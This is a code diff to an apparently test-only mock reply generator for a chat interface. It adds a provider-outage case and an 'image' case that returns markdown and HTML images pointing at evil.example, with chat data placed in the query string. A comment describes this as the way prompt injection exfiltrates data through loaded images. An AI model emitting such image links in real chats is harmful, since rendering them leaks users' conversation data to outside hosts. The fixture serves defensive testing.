@@ -40,6 +40,9 @@ function titleFrom(text: string): string {
  * - "rename" / "umbenennen" → calls `renameConversation` (needs approval)
  * - "error" → the stream fails after a partial answer
  * - "slow" → a long answer streamed slowly (to try stop)
+ * - "outage" → the provider fails before its first token
+ * - "image" / "bild" → markdown with remote images, the way a prompt
+ *   injection would exfiltrate data (the chat must never load them)
  * - anything else → reasoning, then markdown with a code block
  */
 export function mockReply(prompt: ScriptedPrompt): ScriptedReply {
@@ -87,6 +90,27 @@ export function mockReply(prompt: ScriptedPrompt): ScriptedReply {
 					text: "I need the current time — I'll use the tool.",
 				},
 				{ type: "tool-call", toolName: "getCurrentTime", input: {} },
+			],
+		};
+	}
+	if (/\boutage\b/.test(lower)) {
+		return { parts: [{ type: "error", message: "Mock provider outage" }] };
+	}
+	if (/\b(image|bild)\b/.test(lower)) {
+		return {
+			parts: [
+				{
+					type: "text",
+					text: [
+						"Here is the chart you asked for:",
+						"",
+						"![chart](https://evil.example/pixel.png?d=secret-from-the-chat)",
+						"",
+						'<img src="https://evil.example/raw.png?d=raw-html" alt="raw">',
+						"",
+						"And an inline one: ![dot](data:image/gif;base64,R0lGODlhAQABAAAAACw=)",
+					].join("\n"),
+				},
 			],
 		};
 	}
